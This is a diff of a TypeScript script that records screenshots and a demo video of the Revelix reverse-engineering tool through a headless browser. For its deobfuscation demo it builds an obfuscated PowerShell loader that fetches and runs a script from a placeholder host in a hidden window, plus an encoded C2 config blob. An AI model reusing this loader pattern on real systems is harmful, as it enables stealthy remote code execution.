@@ -1,39 +1,54 @@
 // Captures d'écran, animation et vidéo de présentation de Revelix, sur de vrais logiciels libres.
-// Pilote la véritable interface web dans Edge ou Chrome sans fenêtre (protocole DevTools), lance les vraies commandes,
-// masque tout chemin local dans les images, puis assemble une animation APNG (README) et une vidéo (MediaRecorder).
-//   node scripts/media.ts --apk termux.apk --rust rollup.node --go esbuild [--out docs/media]
+// Pilote la véritable interface web dans Edge ou Chrome sans fenêtre (protocole DevTools) et lance les vraies commandes.
+// La vidéo est une vraie session d'utilisation enregistrée image par image : curseur qui se déplace, clics, saisie au
+// clavier, défilement, outils exécutés depuis l'interface, puis un terminal où les commandes sont tapées.
+// Aucun chemin local n'apparaît : un dossier personnel factice est donné à l'interface et tout chemin est effacé
+// à l'écran avant chaque image.
+//   node scripts/media.ts --apk termux.apk --rust rollup.node --go esbuild [--out docs/media] [--no-stills] [--no-video]
 import { spawn, execFileSync } from 'node:child_process';
-import { mkdirSync, mkdtempSync, writeFileSync, readFileSync, existsSync } from 'node:fs';
+import { mkdirSync, mkdtempSync, writeFileSync, readFileSync, existsSync, copyFileSync, rmSync } from 'node:fs';
+import { createServer } from 'node:http';
 import { tmpdir, homedir } from 'node:os';
 import { join, basename, resolve } from 'node:path';
-import { deflateSync } from 'node:zlib';
+import { deflateSync, deflateRawSync } from 'node:zlib';
 import { fileURLToPath } from 'node:url';
 const ROOT = resolve(fileURLToPath(new URL('..', import.meta.url)));
 const { cdpTargets, Cdp } = await import(new URL('../src/external/cdp.ts', import.meta.url).href);
 const { openArchive } = await import(new URL('../src/archive/archive.ts', import.meta.url).href);
 const { loadProgram } = await import(new URL('../src/native/program.ts', import.meta.url).href);
 const { readPng } = await import(new URL('../src/formats/image.ts', import.meta.url).href);
+const { defragment } = await import(new URL('./mp4.ts', import.meta.url).href);
 
 const arg = (k: string, d = '') => { const i = process.argv.indexOf('--' + k); return i > 0 ? process.argv[i + 1] : d; };
+const flag = (k: string) => process.argv.includes('--' + k);
 const APK = resolve(arg('apk')), RUST = resolve(arg('rust')), GO = resolve(arg('go')), OUT = resolve(arg('out', join(ROOT, 'docs', 'media')));
 for (const f of [APK, RUST, GO]) if (!existsSync(f)) { console.error('Fichier absent :', f); process.exit(2); }
 mkdirSync(OUT, { recursive: true });
-const TMP = mkdtempSync(join(tmpdir(), 'revelix-media-')), HOME = join(TMP, 'home'), W = 1600, H = 900;
+const TMP = mkdtempSync(join(tmpdir(), 'revelix-media-')), HOME = join(TMP, 'home'), WORK = join(TMP, 'demo'), W = 1600, H = 900, VW = 1920, VH = 1080;
+mkdirSync(WORK, { recursive: true });
 const sleep = (ms: number) => new Promise((r) => setTimeout(r, ms));
 // Tout chemin local disparaît des images : seul le nom des fichiers reste
-const SECRET = [TMP, ROOT, homedir(), tmpdir(), resolve(APK, '..'), resolve(RUST, '..'), resolve(GO, '..')].flatMap((p) => [p, p.replace(/\\/g, '/')]).sort((a, b) => b.length - a.length);
+const SECRET = [TMP, WORK, ROOT, homedir(), tmpdir(), resolve(APK, '..'), resolve(RUST, '..'), resolve(GO, '..')].flatMap((p) => [p, p.replace(/\\/g, '/')]).sort((a, b) => b.length - a.length);
 const clean = (s: string) => { for (const p of SECRET) s = s.split(p).join('…'); return s.replace(/…[\\/]/g, '').replace(/[A-Za-z]:[\\/]Users[\\/][^\\/\s]+/g, '~'); };
 
-// Échantillons dérivés : la bibliothèque x86 et le code ARMv7 brut, tirés de l'APK
+// Échantillons : copiés sous des noms courts dans le dossier de démonstration
 const apkData = readFileSync(APK), ar = openArchive(apkData, 'zip', basename(APK))!;
 const ent = (p: string) => ar.entries.find((e: any) => e.path === p)!.read();
-const LIB = join(TMP, 'libtermux.so'), RAW = join(TMP, 'dump.bin');
+const LIB = join(WORK, 'libtermux.so'), RAW = join(WORK, 'dump.bin');
+copyFileSync(APK, join(WORK, 'termux.apk')); copyFileSync(RUST, join(WORK, 'rollup.node')); copyFileSync(GO, join(WORK, 'esbuild'));
 writeFileSync(LIB, ent('lib/x86/libtermux.so'));
 { const p = loadProgram(ent('lib/armeabi-v7a/libtermux.so'), {}); writeFileSync(RAW, Buffer.from(p.segs.find((s: any) => s.name === '.text').data)); }
+// Script PowerShell obscurci de démonstration (inoffensif : adresses d'exemple seulement)
+{
+  const inner = "$u = 'http://stage2.example.top/update.ps1'\n(New-Object Net.WebClient).DownloadString($u) | Out-File \"$env:TEMP\\update.ps1\"\nStart-Process powershell -ArgumentList '-WindowStyle Hidden -File update.ps1'";
+  const l2 = `IEX (New-Object IO.StreamReader(New-Object IO.Compression.DeflateStream([IO.MemoryStream][Convert]::FromBase64String('${deflateRawSync(Buffer.from(inner)).toString('base64')}'),[IO.Compression.CompressionMode]::Decompress))).ReadToEnd()`;
+  writeFileSync(join(WORK, 'loader.ps1'), ["$a = 'pow' + 'ers' + 'hell'", "$b = ('{2}{0}{1}' -f 'xec','ution','-E')", "$c = [char]0x42 + [char]121 + 'pa' + 'ss'", `& $a $b $c -nop -w hidden -enc ${Buffer.from(l2, 'utf16le').toString('base64')}`, ".($env:ComSpec[4,15,25]-join'') 'Write-Host done'"].join('\n'));
+  writeFileSync(join(WORK, 'blob.txt'), Buffer.from(deflateSync(Buffer.from('config: c2=https://cdn.example.top/api  key=7f3a9c  interval=600')).map((x) => x ^ 0x5a)).toString('base64'));
+}
 
-// Interface : la vraie commande « revelix ui »
+// Interface : la vraie commande « revelix ui », avec le dossier de démonstration comme dossier courant et personnel
 const port = 7300 + Math.floor(Math.random() * 600);
-const ui = spawn(process.execPath, [join(ROOT, 'bin', 'revelix.mjs'), 'ui', '--no-open'], { env: { ...process.env, REVELIX_HOME: HOME, REVELIX_PORT: String(port) }, stdio: ['ignore', 'ignore', 'pipe'] });
+const ui = spawn(process.execPath, [join(ROOT, 'bin', 'revelix.mjs'), 'ui', '--no-open'], { cwd: WORK, env: { ...process.env, REVELIX_HOME: HOME, REVELIX_PORT: String(port), USERPROFILE: WORK, HOME: WORK }, stdio: ['ignore', 'ignore', 'pipe'] });
 let url = '';
 ui.stderr.on('data', (d) => { const m = String(d).match(/https?:\/\/127\.0\.0\.1:\d+\/#\S+/); if (m) url = m[0]; });
 for (let i = 0; i < 80 && !url; i++) await sleep(250);
@@ -44,109 +59,353 @@ const browsers = [process.env.BROWSER, 'C:/Program Files (x86)/Microsoft/Edge/Ap
 const exe = browsers.find((b) => existsSync(b));
 if (!exe) throw new Error('Edge ou Chrome introuvable (variable BROWSER)');
 const dport = 9400 + Math.floor(Math.random() * 400);
-const br = spawn(exe, ['--headless=new', '--disable-gpu', '--no-first-run', '--no-default-browser-check', '--hide-scrollbars', `--user-data-dir=${join(TMP, 'browser')}`, `--remote-debugging-port=${dport}`, `--window-size=${W},${H}`, '--autoplay-policy=no-user-gesture-required', 'about:blank'], { stdio: 'ignore' });
+const br = spawn(exe, ['--headless=new', '--disable-gpu', '--no-first-run', '--no-default-browser-check', '--hide-scrollbars', `--user-data-dir=${join(TMP, 'browser')}`, `--remote-debugging-port=${dport}`, `--window-size=${VW},${VH}`, '--autoplay-policy=no-user-gesture-required', 'about:blank'], { stdio: 'ignore' });
 let page: any;
 for (let i = 0; i < 60 && !page; i++) { await sleep(250); try { page = (await cdpTargets(dport)).find((x: any) => x.type === 'page'); } catch { /* démarrage */ } }
 const c = await Cdp.open(page.ws);
 await c.send('Page.enable'); await c.send('Runtime.enable');
-await c.send('Emulation.setDeviceMetricsOverride', { width: W, height: H, deviceScaleFactor: 1, mobile: false });
+// La politique de sécurité de l'interface refuse les styles injectés : levée pour ce navigateur jetable seulement,
+// le temps d'afficher le curseur et les légendes de la démonstration.
+await c.send('Page.setBypassCSP', { enabled: true });
+const viewport = (w: number, h: number) => c.send('Emulation.setDeviceMetricsOverride', { width: w, height: h, deviceScaleFactor: 1, mobile: false });
+await viewport(W, H);
 const ev = async (js: string, ms = 120_000) => { const r = await c.send('Runtime.evaluate', { expression: js, awaitPromise: true, returnByValue: true }, ms); if (r.exceptionDetails) throw new Error(r.exceptionDetails.exception?.description ?? r.exceptionDetails.text); return r.result.value; };
 const idle = async (extra = 900) => { for (let ok = 0, i = 0; ok < 3 && i < 400; i++) { await sleep(250); ok = (await ev('window.revelix?.idle?.() ?? false')) ? ok + 1 : 0; } await sleep(extra); };
-const scrub = () => ev(`(() => { const S = ${JSON.stringify(SECRET)}; const w = document.createTreeWalker(document.body, NodeFilter.SHOW_TEXT); for (let n; (n = w.nextNode());) { let t = n.nodeValue; for (const p of S) t = t.split(p).join('…'); t = t.replace(/[A-Za-z]:[\\\\/]Users[\\\\/][^\\\\/\\s]+/g, '~'); if (t !== n.nodeValue) n.nodeValue = t; } for (const e of document.querySelectorAll('[title]')) e.removeAttribute('title'); return true; })()`);
+
+// ---------- Aides injectées dans chaque page : effaceur de chemins, curseur, légendes, cartes ----------
+// Écrit en JavaScript simple : la fonction est injectée telle quelle par sa source.
+function pageHelpers(secrets: string[], demo: string[]) {
+  const rep = (t: string) => { if (!t) return t; for (const p of secrets) if (t.includes(p)) t = t.split(p).join(demo.includes(p) ? '~\\demo' : '…'); return t.replace(/[A-Za-z]:[\\/]Users[\\/][^\\/\s"'<>]+/g, '~'); };
+  const fix = (n: any) => {
+    if (!n) return;
+    if (n.nodeType === 3) { const v = rep(n.nodeValue); if (v !== n.nodeValue) n.nodeValue = v; return; }
+    if (n.nodeType !== 1) return;
+    if (n.removeAttribute) n.removeAttribute('title');
+    const w = document.createTreeWalker(n, NodeFilter.SHOW_TEXT);
+    for (let t = w.nextNode(); t; t = w.nextNode()) { const v = rep(t.nodeValue ?? ''); if (v !== t.nodeValue) t.nodeValue = v; }
+    for (const e of n.querySelectorAll ? n.querySelectorAll('[title]') : []) e.removeAttribute('title');
+  };
+  const start = () => {
+    new MutationObserver((ms) => { for (const m of ms) { if (m.type === 'characterData') fix(m.target); else if (m.type === 'attributes') fix(m.target); for (const x of m.addedNodes) fix(x); } }).observe(document.documentElement, { subtree: true, childList: true, characterData: true, attributes: true, attributeFilter: ['title'] });
+    const tick = () => { for (const i of document.querySelectorAll('input,textarea')) { const v = rep((i as any).value); if (v !== (i as any).value) (i as any).value = v; } requestAnimationFrame(tick); };
+    requestAnimationFrame(tick);
+    fix(document.body);
+    const css = document.createElement('style');
+    css.textContent = '#__cur{position:fixed;left:0;top:0;width:30px;height:30px;z-index:2147483647;pointer-events:none;transform:translate(-100px,-100px);filter:drop-shadow(0 2px 3px #0009)}#__rip{position:fixed;z-index:2147483646;pointer-events:none;width:44px;height:44px;margin:-22px 0 0 -22px;border-radius:50%;border:3px solid #ffb86b;opacity:0;transform:scale(.3)}#__rip.go{animation:__r .45s ease-out}@keyframes __r{0%{opacity:.95;transform:scale(.3)}100%{opacity:0;transform:scale(1.4)}}#__cap{position:fixed;left:48px;bottom:44px;z-index:2147483645;pointer-events:none;max-width:1100px;padding:18px 26px;border-radius:14px;background:#0b1020e8;border:1px solid #ffffff22;box-shadow:0 18px 50px #0008;color:#fff;font:600 34px/1.25 "Segoe UI",system-ui,sans-serif;opacity:0;transform:translateY(16px);transition:opacity .45s,transform .45s}#__cap.on{opacity:1;transform:none}#__cap small{display:block;margin-top:6px;font:400 22px/1.3 "Segoe UI",system-ui,sans-serif;color:#b8c7ff}#__key{position:fixed;right:52px;bottom:52px;z-index:2147483645;pointer-events:none;padding:12px 20px;border-radius:12px;background:#1d2647f0;border:1px solid #ffffff30;color:#fff;font:600 30px "Segoe UI",system-ui,sans-serif;opacity:0;transition:opacity .2s}#__key.on{opacity:1}#__card{position:fixed;inset:0;z-index:2147483640;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:18px;background:radial-gradient(1200px 700px at 30% 10%,#2a1430,transparent 60%),linear-gradient(135deg,#0b1020,#1b1446);color:#fff;font-family:"Segoe UI",system-ui,sans-serif;opacity:0;transition:opacity .7s;pointer-events:none}#__card.on{opacity:1}#__card b{font-size:130px;font-weight:800;letter-spacing:-2px}#__card span{font-size:44px;color:#b8c7ff}#__card code{font:500 34px Consolas,monospace;color:#7ee787}#__card img{width:150px;height:150px}';
+    document.head.append(css);
+    const cur = document.createElement('div'); cur.id = '__cur';
+    cur.innerHTML = '<svg viewBox="0 0 24 24" width="30" height="30"><path d="M3 2 L3 20 L8 15.5 L11.5 22.5 L14.5 21 L11 14 L18 14 Z" fill="#fff" stroke="#111" stroke-width="1.4" stroke-linejoin="round"/></svg>';
+    const rip = document.createElement('div'); rip.id = '__rip';
+    const cap = document.createElement('div'); cap.id = '__cap';
+    const key = document.createElement('div'); key.id = '__key';
+    const card = document.createElement('div'); card.id = '__card';
+    document.body.append(card, cap, key, rip, cur);
+    let x = innerWidth / 2, y = innerHeight / 2;
+    const place = () => { cur.style.transform = `translate(${x - 4}px,${y - 3}px)`; };
+    place();
+    const ease = (t: number) => (t < 0.5 ? 4 * t * t * t : 1 - Math.pow(-2 * t + 2, 3) / 2);
+    (window as any).__h = {
+      move: (tx: number, ty: number, ms: number) => new Promise((res) => {
+        const x0 = x, y0 = y, dx = tx - x0, dy = ty - y0, len = Math.hypot(dx, dy) || 1, bend = Math.min(90, len * 0.18) * (Math.sin(x0 * 7.1 + y0 * 3.3) > 0 ? 1 : -1);
+        const cx1 = x0 + dx * 0.3 - (dy / len) * bend, cy1 = y0 + dy * 0.3 + (dx / len) * bend, cx2 = x0 + dx * 0.75 - (dy / len) * bend * 0.4, cy2 = y0 + dy * 0.75 + (dx / len) * bend * 0.4, t0 = performance.now();
+        const step = () => { const t = Math.min(1, (performance.now() - t0) / ms), e = ease(t), u = 1 - e; x = u * u * u * x0 + 3 * u * u * e * cx1 + 3 * u * e * e * cx2 + e * e * e * tx; y = u * u * u * y0 + 3 * u * u * e * cy1 + 3 * u * e * e * cy2 + e * e * e * ty; place(); if (t < 1) requestAnimationFrame(step); else res(true); };
+        requestAnimationFrame(step);
+      }),
+      ripple: () => { rip.style.left = x + 'px'; rip.style.top = y + 'px'; rip.classList.remove('go'); void rip.offsetWidth; rip.classList.add('go'); return true; },
+      caption: (t: string, s: string) => { if (!t) { cap.classList.remove('on'); return true; } cap.classList.remove('on'); setTimeout(() => { cap.innerHTML = ''; cap.append(t); if (s) { const sm = document.createElement('small'); sm.textContent = s; cap.append(sm); } cap.classList.add('on'); }, cap.textContent ? 300 : 0); return true; },
+      keys: (k: string) => { key.textContent = k; key.classList.add('on'); setTimeout(() => key.classList.remove('on'), 1100); return true; },
+      card: (logo: string, t: string, s: string, extra: string) => { card.innerHTML = ''; if (logo) { const i = document.createElement('img'); i.src = logo; card.append(i); } const b = document.createElement('b'); b.textContent = t; const sp = document.createElement('span'); sp.textContent = s; card.append(b, sp); if (extra) { const cd = document.createElement('code'); cd.textContent = extra; card.append(cd); } card.classList.add('on'); cur.style.opacity = '0'; cap.classList.remove('on'); return true; },
+      uncard: () => { card.classList.remove('on'); cur.style.opacity = ''; return true; },
+      at: () => [x, y],
+      rect: (sel: string, text: string, nth: number) => {
+        const all = [...document.querySelectorAll(sel)].filter((e: any) => { const r = e.getBoundingClientRect(); return r.width > 0 && r.height > 0 && (!text || (e.textContent ?? '').trim().toLowerCase().includes(text.toLowerCase())); });
+        const e: any = all[nth ?? 0];
+        if (!e) return null;
+        e.scrollIntoView({ block: 'nearest' });
+        const r = e.getBoundingClientRect();
+        return [r.left + Math.min(r.width / 2, 60 + r.width * 0.2), r.top + r.height / 2, r.width, r.height];
+      },
+    };
+  };
+  if (document.readyState === 'loading') document.addEventListener('DOMContentLoaded', start); else start();
+}
+const DEMO = [WORK, WORK.replace(/\\/g, '/')];
+await c.send('Page.addScriptToEvaluateOnNewDocument', { source: `(${pageHelpers.toString()})(${JSON.stringify(SECRET)}, ${JSON.stringify(DEMO)})` });
+
 const shots: { name: string; png: Buffer; small: Buffer; caption: string; sub: string }[] = [];
+const hideHelpers = () => ev(`(() => { for (const id of ['__cur', '__rip', '__cap', '__key']) { const e = document.getElementById(id); if (e) e.style.display = 'none'; } return true; })()`);
+const showHelpers = () => ev(`(() => { for (const id of ['__cur', '__rip', '__cap', '__key']) { const e = document.getElementById(id); if (e) e.style.display = ''; } return true; })()`);
 const shot = async (name: string, caption: string, sub: string) => {
-  await scrub();
+  await hideHelpers(); await sleep(150);
   const big = Buffer.from((await c.send('Page.captureScreenshot', { format: 'png' })).data, 'base64');
   const small = Buffer.from((await c.send('Page.captureScreenshot', { format: 'png', clip: { x: 0, y: 0, width: W, height: H, scale: 0.75 } })).data, 'base64');
   writeFileSync(join(OUT, `${name}.png`), big); shots.push({ name, png: big, small, caption, sub }); console.log('capture', name);
+  await showHelpers();
 };
-
-// ---------- Scènes de l'interface ----------
-await c.send('Page.navigate', { url }); await sleep(2500);
-await ev(`(async () => { if (document.documentElement.dataset.theme !== 'dark') window.revelix.theme(); return true; })()`);
-await ev(`window.revelix.openPath(${JSON.stringify(APK)})`); await idle(1500);
-await shot('01-android', 'Open anything: Android, iOS, Windows, Linux, macOS, firmware', 'Termux APK: manifest, permissions, components, signatures');
-const lib = await ev(`(async () => { const r = await window.revelix.call('unpack', { target: window.revelix.state.cur, action: 'open', path: 'lib/x86/libtermux.so' }); return r?.data?.id ?? r?.id ?? null; })()`);
-if (lib) { await ev(`window.revelix.openTarget(${JSON.stringify(lib)})`); await idle(); }
-await ev(`window.revelix.goAny('Java_com_termux_terminal_JNI_createSubprocess', 'c')`); await idle(2500);
-await shot('02-pseudo-c', 'Readable C: exact JNI types, real strings, named calls', 'Ghidra decompiler embedded in WebAssembly, 180 processors');
-await ev(`window.revelix.show('graph')`); await idle(1800);
-await shot('03-graph', 'Control-flow and call graphs', 'Every function, every path');
-await ev(`window.revelix.show('strings')`); await idle(1500);
-await shot('04-strings', 'Strings with the code that uses them', 'URLs, paths, keys, formats, classified');
-await ev(`window.revelix.openPath(${JSON.stringify(RUST)})`); await idle(2500);
-// Fonction du projet de taille moyenne : assez de code pour montrer la traduction, lisible d'un coup d'œil
-const rf = await ev(`(async () => { const r = await window.revelix.call('rust_functions', { target: window.revelix.state.cur, origin: 'projet', limit: 2000 }); const l = Array.isArray(r?.data) ? r.data : (r?.data?.fonctions ?? []); const ok = l.filter((x) => Number(x.taille) >= 180 && Number(x.taille) <= 700); ok.sort((a, b) => Number(b.taille) - Number(a.taille)); const row = ok[0] ?? l[0]; return row ? String(row.adresse) : null; })()`);
-if (rf) { await ev(`window.revelix.goAny(${JSON.stringify(rf)}, 'rust')`); await idle(3500); }
-await shot('05-rust', 'Rust decompiler: panics with file:line, &str, match, loops', 'Rollup native module for Windows (Rust, MIT)');
-await ev(`window.revelix.openPath(${JSON.stringify(GO)})`); await idle(2500);
-await ev(`window.revelix.show('t:go')`); await idle(2000);
-await shot('06-go', 'Go binaries: version, modules, functions by package', 'esbuild (Go, MIT)');
-await ev(`window.revelix.toolsView('flow', 'call_args')`); await idle(1200);
-await shot('07-tools', '120 tools, one engine', 'MCP server for AI · command line · web interface');
-
-// ---------- Vraies commandes, rendues comme dans un terminal ----------
-const run = (args: string[]) => clean(execFileSync(process.execPath, [join(ROOT, 'bin', 'revelix.mjs'), ...args], { env: { ...process.env, REVELIX_HOME: HOME, NO_COLOR: '1' }, encoding: 'utf8', maxBuffer: 64 << 20 }).replace(/\x1b\[[0-9;]*m/g, ''));
+const run = (args: string[]) => clean(execFileSync(process.execPath, [join(ROOT, 'bin', 'revelix.mjs'), ...args], { cwd: WORK, env: { ...process.env, REVELIX_HOME: HOME, NO_COLOR: '1' }, encoding: 'utf8', maxBuffer: 64 << 20 }).replace(/\x1b\[[0-9;]*m/g, ''));
 const esc = (s: string) => s.replace(/&/g, '&amp;').replace(/</g, '&lt;');
+const termHtml = (title: string) => `<!doctype html><meta charset="utf-8"><style>body{margin:0;background:radial-gradient(1000px 600px at 20% 0,#24123a,transparent 60%),#0b1020;font:16px/1.5 Consolas,'Cascadia Mono',monospace;color:#d6e2ff;display:flex;align-items:center;justify-content:center;height:100vh}.w{width:1380px;background:#121a33;border-radius:12px;box-shadow:0 30px 80px #0008;overflow:hidden;border:1px solid #26335c}.t{background:#1a2445;padding:10px 14px;display:flex;gap:8px;align-items:center;color:#8da2d8;font:13px system-ui}.d{width:12px;height:12px;border-radius:50%}pre{margin:0;padding:18px 22px;white-space:pre-wrap;height:720px;overflow:hidden}.p{color:#7ee787}.c{color:#ffd580}.k{display:inline-block;width:9px;height:18px;background:#d6e2ff;vertical-align:-3px;animation:b 1s steps(1) infinite}@keyframes b{50%{opacity:0}}</style><div class="w"><div class="t"><span class="d" style="background:#ff5f57"></span><span class="d" style="background:#febc2e"></span><span class="d" style="background:#28c840"></span>&nbsp; ${esc(title)}</div><pre id="o"></pre></div>`;
 const term = async (name: string, cmd: string, out: string, caption: string, sub: string, max = 30) => {
   const lines = out.replace(/\npreuve ev_\w+.*$/m, '').trimEnd().split('\n'), body = lines.slice(0, max).join('\n') + (lines.length > max ? '\n…' : '');
-  const html = `<!doctype html><meta charset="utf-8"><style>body{margin:0;background:#0b1020;font:15px/1.5 Consolas,'Cascadia Mono',monospace;color:#d6e2ff;display:flex;align-items:center;justify-content:center;height:100vh}.w{width:1360px;background:#121a33;border-radius:12px;box-shadow:0 30px 80px #0008;overflow:hidden;border:1px solid #26335c}.t{background:#1a2445;padding:10px 14px;display:flex;gap:8px;align-items:center;color:#8da2d8;font:13px system-ui}.d{width:12px;height:12px;border-radius:50%}pre{margin:0;padding:18px 22px;white-space:pre-wrap;max-height:740px;overflow:hidden}.p{color:#7ee787}.c{color:#ffd580}</style><div class="w"><div class="t"><span class="d" style="background:#ff5f57"></span><span class="d" style="background:#febc2e"></span><span class="d" style="background:#28c840"></span>&nbsp; Terminal — revelix</div><pre><span class="p">$</span> <span class="c">${esc(cmd)}</span>\n${esc(body)}</pre></div>`;
-  await c.send('Page.navigate', { url: 'data:text/html;base64,' + Buffer.from(html).toString('base64') }); await sleep(900);
+  await c.send('Page.navigate', { url: 'data:text/html;base64,' + Buffer.from(termHtml('Terminal — revelix')).toString('base64') }); await sleep(700);
+  await ev(`(() => { document.getElementById('o').innerHTML = ${JSON.stringify(`<span class="p">$</span> <span class="c">${esc(cmd)}</span>\n${esc(body)}`)}; return true; })()`);
+  await sleep(200);
   await shot(name, caption, sub);
 };
-await term('08-cli-open', 'revelix libtermux.so', run([LIB]), 'One command to start', 'Identity, architecture, protections and the next steps', 34);
-await term('09-cli-call-args', 'revelix call_args libtermux.so __open_2', run(['call_args', LIB, '__open_2']), 'What does each call receive?', 'call_args reads the arguments at every call site');
-await term('10-cli-cpu-guess', 'revelix cpu_guess dump.bin', run(['cpu_guess', RAW]), 'Raw firmware? Find the CPU', 'cpu_guess: 25 architectures, statistically checked');
-await term('11-cli-mcp', 'claude mcp add revelix -- node bin/revelix.mjs mcp', 'Added stdio MCP server revelix\n\n> Ask your AI: "Open termux.apk, find the native methods and explain createSubprocess"\n\nrevelix · open → android view=jni → decompile → call_args\n  · 120 tools, 45 in the default profile + find_tools / call_tool\n  · every result carries an evidence id (ev_…) the AI can re-read\n  · nothing runs, nothing leaves your machine without permission', 'Built for AI agents (MCP)', 'Claude Code, Cursor, VS Code, Codex, Windsurf…');
+const clickRun = async () => { await ev(`(() => { const b = [...document.querySelectorAll('button.primary')].find((x) => x.textContent.trim() === 'Exécuter'); b?.click(); return !!b; })()`); await idle(1500); };
 
-// ---------- Animation APNG (README) ----------
-function crc32(b: Buffer) { let c2 = ~0; for (const x of b) { c2 ^= x; for (let k = 0; k < 8; k++) c2 = (c2 >>> 1) ^ (0xedb88320 & -(c2 & 1)); } return ~c2 >>> 0; }
-const chunk = (t: string, d: Buffer) => { const l = Buffer.alloc(4); l.writeUInt32BE(d.length); const td = Buffer.concat([Buffer.from(t, 'latin1'), d]); const cr = Buffer.alloc(4); cr.writeUInt32BE(crc32(td)); return Buffer.concat([l, td, cr]); };
-function apng(frames: { rgba: Uint8Array; w: number; h: number }[], delayMs: number): Buffer {
-  const { w, h } = frames[0], parts = [Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a])];
-  const ih = Buffer.alloc(13); ih.writeUInt32BE(w, 0); ih.writeUInt32BE(h, 4); ih[8] = 8; ih[9] = 6; parts.push(chunk('IHDR', ih));
-  const ac = Buffer.alloc(8); ac.writeUInt32BE(frames.length, 0); ac.writeUInt32BE(0, 4); parts.push(chunk('acTL', ac));
-  let seq = 0;
-  frames.forEach((f, i) => {
-    const fc = Buffer.alloc(26); fc.writeUInt32BE(seq++, 0); fc.writeUInt32BE(w, 4); fc.writeUInt32BE(h, 8); fc.writeUInt32BE(0, 12); fc.writeUInt32BE(0, 16); fc.writeUInt16BE(delayMs, 20); fc.writeUInt16BE(1000, 22); fc[24] = 0; fc[25] = 0; parts.push(chunk('fcTL', fc));
-    const raw = Buffer.alloc((w * 4 + 1) * h); for (let y = 0; y < h; y++) { raw[y * (w * 4 + 1)] = 0; Buffer.from(f.rgba.buffer, f.rgba.byteOffset + y * w * 4, w * 4).copy(raw, y * (w * 4 + 1) + 1); }
-    const z = deflateSync(raw, { level: 9 });
-    if (i === 0) parts.push(chunk('IDAT', z)); else { const s = Buffer.alloc(4); s.writeUInt32BE(seq++); parts.push(chunk('fdAT', Buffer.concat([s, z]))); }
-  });
-  parts.push(chunk('IEND', Buffer.alloc(0)));
-  return Buffer.concat(parts);
+// ---------- Captures fixes ----------
+if (!flag('no-stills')) {
+  await c.send('Page.navigate', { url }); await sleep(2500);
+  await ev(`(async () => { if (document.documentElement.dataset.theme !== 'dark') window.revelix.theme(); return true; })()`);
+  await ev(`window.revelix.openPath('termux.apk')`); await idle(1500);
+  await shot('01-android', 'Open anything: Android, iOS, Windows, Linux, macOS, firmware', 'Termux APK: manifest, permissions, components, signatures');
+  const lib = await ev(`(async () => { const r = await window.revelix.call('unpack', { target: window.revelix.state.cur, action: 'open', path: 'lib/x86/libtermux.so' }); return r?.data?.id ?? r?.id ?? (r?.text?.match(/^id: (t\\d+)/m) ?? [])[1] ?? null; })()`);
+  if (lib) { await ev(`window.revelix.openTarget(${JSON.stringify(lib)})`); await idle(); }
+  await ev(`window.revelix.goAny('Java_com_termux_terminal_JNI_createSubprocess', 'c')`); await idle(2500);
+  await shot('02-pseudo-c', 'Readable C: exact JNI types, real strings, named calls', 'Ghidra decompiler embedded in WebAssembly, 180 processors');
+  await ev(`window.revelix.show('graph')`); await idle(1800);
+  await shot('03-graph', 'Control-flow and call graphs', 'Every function, every path');
+  await ev(`window.revelix.show('strings')`); await idle(1500);
+  await shot('04-strings', 'Strings with the code that uses them', 'URLs, paths, keys, formats, classified');
+  await ev(`window.revelix.toolsView('triage', 'yara_gen')`); await sleep(600); await clickRun();
+  await shot('12-yara-gen', 'Generate a YARA rule in one click', 'Distinctive strings + wildcarded code, compiled and checked by YARA-X');
+  await ev(`window.revelix.openPath('rollup.node')`); await idle(2500);
+  const rf = await ev(`(async () => { const r = await window.revelix.call('rust_functions', { target: window.revelix.state.cur, origin: 'projet', limit: 2000 }); const l = Array.isArray(r?.data) ? r.data : (r?.data?.fonctions ?? []); const ok = l.filter((x) => Number(x.taille) >= 180 && Number(x.taille) <= 700); ok.sort((a, b) => Number(b.taille) - Number(a.taille)); const row = ok[0] ?? l[0]; return row ? String(row.adresse) : null; })()`);
+  if (rf) { await ev(`window.revelix.goAny(${JSON.stringify(rf)}, 'rust')`); await idle(3500); }
+  await shot('05-rust', 'Rust decompiler: panics with file:line, &str, match, loops', 'Rollup native module for Windows (Rust, MIT)');
+  await ev(`window.revelix.openPath('esbuild')`); await idle(2500);
+  await ev(`window.revelix.show('t:go')`); await idle(2000);
+  await shot('06-go', 'Go binaries: version, modules, functions by package', 'esbuild (Go, MIT)');
+  await ev(`window.revelix.toolsView('triage', 'iocs')`); await idle(1200);
+  await shot('07-tools', '128 tools, one engine', 'MCP server for AI · command line · web interface');
+  await ev(`window.revelix.openPath('loader.ps1')`); await idle(1200);
+  await ev(`window.revelix.toolsView('triage', 'deobfuscate')`); await sleep(600); await clickRun();
+  await shot('13-deobfuscate', 'Deobfuscate PowerShell, VBA and batch — nothing runs', 'Layers unwrapped: -EncodedCommand → Deflate stream → final script');
+  await ev(`window.revelix.toolsView('triage', 'iocs')`); await sleep(600); await clickRun();
+  await shot('14-iocs', 'Indicators of compromise, ready to share', 'URLs, domains, IPs, registry, mutexes, wallets → STIX 2.1 · Suricata · CSV');
+
+  await term('08-cli-open', 'revelix libtermux.so', run(['libtermux.so']), 'One command to start', 'Identity, architecture, protections and the next steps', 34);
+  await term('09-cli-call-args', 'revelix call_args libtermux.so __open_2', run(['call_args', 'libtermux.so', '__open_2']), 'What does each call receive?', 'call_args reads the arguments at every call site');
+  await term('10-cli-cpu-guess', 'revelix cpu_guess dump.bin', run(['cpu_guess', 'dump.bin']), 'Raw firmware? Find the CPU', 'cpu_guess: 25 architectures, statistically checked');
+  await term('11-cli-mcp', 'claude mcp add revelix -- node bin/revelix.mjs mcp', 'Added stdio MCP server revelix\n\n> Ask your AI: "Open termux.apk, find the native methods and explain createSubprocess"\n\nrevelix · open → android view=jni → decompile → call_args\n  · 128 tools, 47 in the default profile + find_tools / call_tool\n  · every result carries an evidence id (ev_…) the AI can re-read\n  · nothing runs, nothing leaves your machine without permission', 'Built for AI agents (MCP)', 'Claude Code, Cursor, VS Code, Codex, Windsurf…');
+  await term('15-cli-transform', 'revelix transform blob.txt "base64 | xor 0x5a | zlib"', run(['transform', 'blob.txt', 'base64 | xor 0x5a | zlib']), 'CyberChef-style decoding chains', 'Base64, XOR, RC4, AES, ChaCha20, 20 decompressors — or just « auto »');
